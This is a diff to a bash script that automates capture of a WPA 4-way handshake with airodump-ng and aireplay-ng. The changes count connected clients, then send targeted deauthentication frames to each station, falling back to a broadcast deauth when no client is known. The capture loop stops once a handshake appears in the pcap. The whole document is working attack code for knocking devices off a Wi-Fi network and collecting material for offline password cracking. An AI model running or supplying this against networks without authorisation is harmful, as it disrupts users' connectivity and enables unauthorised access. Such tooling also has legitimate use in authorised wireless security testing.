@@ -30,6 +30,14 @@ log "Monitor interface: $MON_IFACE"
 
 scan_and_select
 
+# Find out how many devices are actually connected before spending any rounds —
+# a deauth only produces a handshake when there is a client to kick off.
+count_clients
+if [[ "$CLIENT_COUNT" -eq 0 ]]; then
+    ask "No clients seen on '$ESSID'. Run the capture rounds anyway?" \
+        || die "aborted — reconnect a device to '$ESSID', then retry"
+fi
+
 log "Capturing handshake. A short deauth each round nudges a connected device to"
 log "reconnect, which puts the WPA 4-way handshake on the air to be captured."
 sudo airodump-ng --bssid "$BSSID" --channel "$CHANNEL" \
@@ -39,9 +47,22 @@ sleep 3
 
 GOT=0
 for ((r=1; r<=CAP_ROUNDS; r++)); do
-    log "Round $r/$CAP_ROUNDS..."
-    [[ "$DEAUTH_COUNT" -gt 0 ]] && \
-        sudo aireplay-ng --deauth "$DEAUTH_COUNT" -a "$BSSID" "$MON_IFACE" >/dev/null 2>&1 || true
+    log "Round $r/$CAP_ROUNDS — deauthing '$ESSID' ($BSSID, ch $CHANNEL), ${CLIENT_COUNT} client(s) known"
+    if [[ "$DEAUTH_COUNT" -gt 0 ]]; then
+        if [[ "$CLIENT_COUNT" -gt 0 ]]; then
+            # targeted deauth: hit each associated station directly (most reliable)
+            for sta in "${CLIENTS[@]}"; do
+                log "  -> deauth $DEAUTH_COUNT to client $sta on $BSSID"
+                sudo aireplay-ng --deauth "$DEAUTH_COUNT" -a "$BSSID" -c "$sta" \
+                    "$MON_IFACE" >/dev/null 2>&1 || true
+            done
+        else
+            # no known clients: fall back to a broadcast deauth
+            log "  -> broadcast deauth $DEAUTH_COUNT to $BSSID (no known clients)"
+            sudo aireplay-ng --deauth "$DEAUTH_COUNT" -a "$BSSID" \
+                "$MON_IFACE" >/dev/null 2>&1 || true
+        fi
+    fi
     sleep "$ROUND_SECS"
     latest="$(ls -t "$CAP"-*.cap 2>/dev/null | head -1 || true)"
     if [[ -n "$latest" ]] && have_handshake "$latest"; then GOT=1; PCAP="$latest"; break; fi
